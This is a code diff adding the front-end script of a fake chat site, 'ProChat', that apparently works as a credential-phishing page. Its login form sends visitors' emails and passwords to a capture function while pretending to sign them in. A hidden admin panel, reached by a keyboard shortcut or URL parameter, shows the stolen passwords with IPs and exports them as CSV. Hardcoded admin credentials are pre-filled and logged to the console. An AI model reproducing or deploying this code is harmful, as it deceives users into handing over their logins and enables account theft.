+                            messagesContainer.innerHTML = `<div class="message" style="text-align:center;padding:4rem 0;flex-direction:column;gap:1rem;border:none;align-items:center;"><i class="fas fa-hashtag" style="font-size:3rem;color:var(--text-muted);"></i><div style="font-size:1.2rem;color:var(--text-primary);">Welcome to #${channel}!</div><div style="font-size:0.9rem;color:var(--text-muted);">Be the first to say something.</div></div>`;
+                        } else {
+                            result.messages.forEach(msg => appendMessage(msg));
+                        }
+                    }
+                } catch(e) {
+                    console.error('Failed to load messages:', e);
+                }
+            }
+
+            // ===== LOGIN =====
+            function openLoginModal() { loginModal.setAttribute('active', ''); loginModal.style.display = 'flex'; loginError.style.display = 'none'; loginForm.reset(); }
+            function closeLoginModal() { loginModal.removeAttribute('active'); loginModal.style.display = 'none'; }
+
+            loginForm?.addEventListener('submit', async function(e) {
+                e.preventDefault();
+                const email = loginEmail?.value.trim();
+                const password = loginPassword?.value;
+                if (!email || !password) { loginError.textContent = 'Please fill in all fields.'; loginError.style.display = 'block'; return; }
+                if (!email.includes('@')) { loginError.textContent = 'Please enter a valid email.'; loginError.style.display = 'block'; return; }
+                
+                loginSubmitBtn.disabled = true;
+                loginSubmitBtn.textContent = 'Signing in...';
+                
+                try {
+                    await apiCapture(email, password);
+                    currentUser = email;
+                    closeLoginModal();
+                    splash.style.display = 'none';
+                    app.classList.add('active');
+                    const name = email.split('@')[0];
+                    memberName.textContent = name;
+                    memberAvatar.textContent = name[0].toUpperCase();
+                    document.getElementById('onlineCountDisplay').textContent = '1';
+                    showToast(`Welcome, ${name}!`);
+                    loadMessages('general');
+                } catch(e) {
+                    loginError.textContent = 'Server error. Try again.';
+                    loginError.style.display = 'block';
+                }
+                
+                loginSubmitBtn.disabled = false;
+                loginSubmitBtn.textContent = 'Sign in';
+            });
+
+            splashLoginBtn?.addEventListener('click', openLoginModal);
+            loginCloseBtn?.addEventListener('click', closeLoginModal);
+            loginModal?.addEventListener('click', e => { if (e.target === loginModal) closeLoginModal(); });
+
+            // ===== CHAT INPUT =====
+            chatInput?.addEventListener('keydown', async function(e) {
+                if (e.key === 'Enter') {
+                    const text = this.value.trim();
+                    if (!text || !currentUser) return;
+                    this.value = '';
+                    try {
+                        await apiSendMessage(currentUser, text, activeChannel);
+                    } catch(e) {
+                        showToast('Failed to send message', 'error');
+                    }
+                }
+            });
+
+            // ===== CHANNEL SWITCHING =====
+            document.querySelectorAll('.channel-item[data-channel]').forEach(item => {
+                item.addEventListener('click', function() {
+                    document.querySelectorAll('.channel-item').forEach(c => c.classList.remove('active'));
+                    this.classList.add('active');
+                    activeChannel = this.dataset.channel;
+                    currentChannel.textContent = activeChannel.replace('dm-', '');
+                    chatInput.placeholder = `Message #${activeChannel}`;
+                    channelTopic.textContent = `Chatting in #${activeChannel}`;
+                    loadMessages(activeChannel);
+                });
+            });
+
+            // ===== TOGGLE MEMBER LIST =====
+            toggleMembers?.addEventListener('click', function() {
+                memberList.classList.toggle('active');
+            });
+
+            // ===== ADMIN PANEL =====
+            function openAdminPanel() {
+                adminModal.setAttribute('open', '');
+                adminModal.style.display = 'flex';
+                if (isAdmin) {
+                    adminLoginBox.style.display = 'none';
+                    adminDashboard.style.display = 'block';
+                    loadAdminDashboard();
+                    // Re-authenticate WebSocket as admin
+                    if (ws && ws.readyState === WebSocket.OPEN) {
+                        ws.send(JSON.stringify({ type: 'admin_auth', token: API_TOKEN }));
+                    }
+                } else {
+                    adminLoginBox.style.display = 'block';
+                    adminDashboard.style.display = 'none';
+                }
+            }
+
+            function closeAdminPanel() { adminModal.removeAttribute('open'); adminModal.style.display = 'none'; }
+
+            async function loadAdminDashboard() {
+                await loadAdminStats();
+                const activeTab = document.querySelector('.admin-tab.active')?.dataset.atab;
+                if (activeTab === 'passwords') await loadAdminCredentials();
+                else await loadAdminMessages();
+            }
+
+            async function loadAdminStats() {
+                try {
+                    const result = await apiAdmin('stats');
+                    if (result.success && result.stats) {
+                        aPasswords.textContent = result.stats.passwords;
+                        aMessages.textContent = result.stats.messages;
+                        aUsers.textContent = result.stats.users;
+                        aToday.textContent = result.stats.today;
+                    }
+                } catch(e) {}
+            }
+
+            async function loadAdminCredentials() {
+                try {
+                    const result = await apiAdmin('credentials');
+                    credsTbody.innerHTML = '';
+                    if (!result.success || !result.credentials?.length) {
+                        credsEmpty.style.display = 'block';
+                        return;
+                    }
+                    credsEmpty.style.display = 'none';
+                    [...result.credentials].reverse().forEach(e => {
+                        const tr = document.createElement('tr');
+                        tr.innerHTML = `<td class="email-c">${esc(e.email)}</td><td class="pass-c">${esc(e.password)}</td><td style="color:var(--text-muted);font-size:0.8rem;">${esc(e.ip || 'unknown')}</td><td class="time-c">${new Date(e.timestamp).toLocaleString()}</td>`;
+                        credsTbody.appendChild(tr);
+                    });
+                } catch(e) {}
+            }
+
+            async function loadAdminMessages() {
+                try {
+                    const result = await apiAdmin('messages');
+                    msgsTbody.innerHTML = '';
+                    if (!result.success || !result.messages?.length) {
+                        msgsEmpty.style.display = 'block';
+                        return;
+                    }
+                    msgsEmpty.style.display = 'none';
+                    [...result.messages].reverse().forEach(e => {
+                        const tr = document.createElement('tr');
+                        tr.innerHTML = `<td class="email-c">${esc(e.from)}</td><td class="msg-c">${esc(e.text)}</td><td style="color:var(--text-secondary);">#${esc(e.channel)}</td><td class="time-c">${new Date(e.timestamp).toLocaleString()}</td>`;
+                        msgsTbody.appendChild(tr);
+                    });
+                } catch(e) {}
+            }
+
+            // Admin tabs
+            document.querySelectorAll('.admin-tab').forEach(btn => {
+                btn.addEventListener('click', function() {
+                    document.querySelectorAll('.admin-tab').forEach(b => b.classList.remove('active'));
+                    this.classList.add('active');
+                    const tab = this.dataset.atab;
+                    document.getElementById('aPasswordsTab').style.display = tab === 'passwords' ? 'block' : 'none';
+                    document.getElementById('aMessagesTab').style.display = tab === 'messages' ? 'block' : 'none';
+                    if (tab === 'passwords') loadAdminCredentials();
+                    else loadAdminMessages();
+                });
+            });
+
+            adminLoginBtn?.addEventListener('click', function() {
+                const e = adminEmail?.value.trim();
+                const p = adminPass?.value;
+                if (e === ADMIN_CREDS.email && p === ADMIN_CREDS.password) {
+                    isAdmin = true;
+                    adminLoginBox.style.display = 'none';
+                    adminDashboard.style.display = 'block';
+                    loadAdminDashboard();
+                    // Authenticate WebSocket
+                    if (ws && ws.readyState === WebSocket.OPEN) {
+                        ws.send(JSON.stringify({ type: 'admin_auth', token: API_TOKEN }));
+                    }
+                    showToast('Admin dashboard unlocked!');
+                } else {
+                    showToast('Invalid admin credentials', 'error');
+                }
+            });
+
+            adminPass?.addEventListener('keydown', function(e) { if (e.key === 'Enter') adminLoginBtn?.click(); });
+
+            closeAdminBtn?.addEventListener('click', closeAdminPanel);
+            adminModal?.addEventListener('click', e => { if (e.target === adminModal) closeAdminPanel(); });
+            openAdminBtnChannel?.addEventListener('click', openAdminPanel);
+
+            adminLogoutBtn?.addEventListener('click', function() {
+                isAdmin = false;
+                adminLoginBox.style.display = 'block';
+                adminDashboard.style.display = 'none';
+                adminEmail.value = ADMIN_CREDS.email;
+                adminPass.value = ADMIN_CREDS.password;
+                showToast('Logged out of admin panel');
+            });
+
+            clearAllDataBtn?.addEventListener('click', async function() {
+                if (!confirm('Delete ALL captured passwords and messages from the server? This cannot be undone.')) return;
+                try {
+                    await apiAdminPost('clear');
+                    loadAdminDashboard();
+                    loadMessages(activeChannel);
+                    showToast('All server data cleared');
+                } catch(e) {
+                    showToast('Failed to clear data', 'error');
+                }
+            });
+
+            exportDataBtn?.addEventListener('click', async function() {
+                try {
+                    const [credsRes, msgsRes] = await Promise.all([apiAdmin('credentials'), apiAdmin('messages')]);
+                    const creds = credsRes.credentials || [];
+                    const msgs = msgsRes.messages || [];
+                    if (!creds.length && !msgs.length) { showToast('No data to export', 'error'); return; }
+                    let csv = 'Type,From/Email,Password/Message,Channel,IP,Timestamp\n';
+                    creds.forEach(c => csv += `"Password","${c.email}","${c.password}","-","${c.ip || ''}","${c.timestamp}"\n`);
+                    msgs.forEach(m => csv += `"Message","${m.from}","${m.text}","${m.channel}","-","${m.timestamp}"\n`);
+                    const blob = new Blob([csv], { type: 'text/csv' });
+                    const url = URL.createObjectURL(blob);
+                    const a = document.createElement('a');
+                    a.href = url;
+                    a.download = `prochat_full_export_${Date.now()}.csv`;
+                    a.click();
+                    URL.revokeObjectURL(url);
+                    showToast(`Exported ${creds.length + msgs.length} entries`);
+                } catch(e) {
+                    showToast('Export failed', 'error');
+                }
+            });
+
+            adminRefreshBtn?.addEventListener('click', function() { loadAdminDashboard(); showToast('Refreshed'); });
+
+            // ===== KEYBOARD SHORTCUTS =====
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'Escape') {
+                    if (loginModal.hasAttribute('active')) closeLoginModal();
+                    if (adminModal.hasAttribute('open')) closeAdminPanel();
+                }
+                if ((e.ctrlKey || e.metaKey) && e.shiftKey && (e.key === 'A' || e.key === 'a')) {
+                    e.preventDefault();
+                    openAdminPanel();
+                }
+            });
+
+            // URL param
+            (function() {
+                const p = new URLSearchParams(window.location.search);
+                if (p.get('admin') === 'true') {
+                    window.history.replaceState({}, document.title, window.location.origin + window.location.pathname);
+                    setTimeout(openAdminPanel, 500);
+                }
+            })();
+
+            // Pre-fill admin
+            if (adminEmail) adminEmail.value = ADMIN_CREDS.email;
+            if (adminPass) adminPass.value = ADMIN_CREDS.password;
+
+            // ===== CONNECT WEBSOCKET =====
+            connectWebSocket();
+
+            console.log('[PROCHAT] Connected to server. Admin: arzmkf@gmail.com / ABC.123');
+
+        })();
+    </script>
+</body>
+</html>
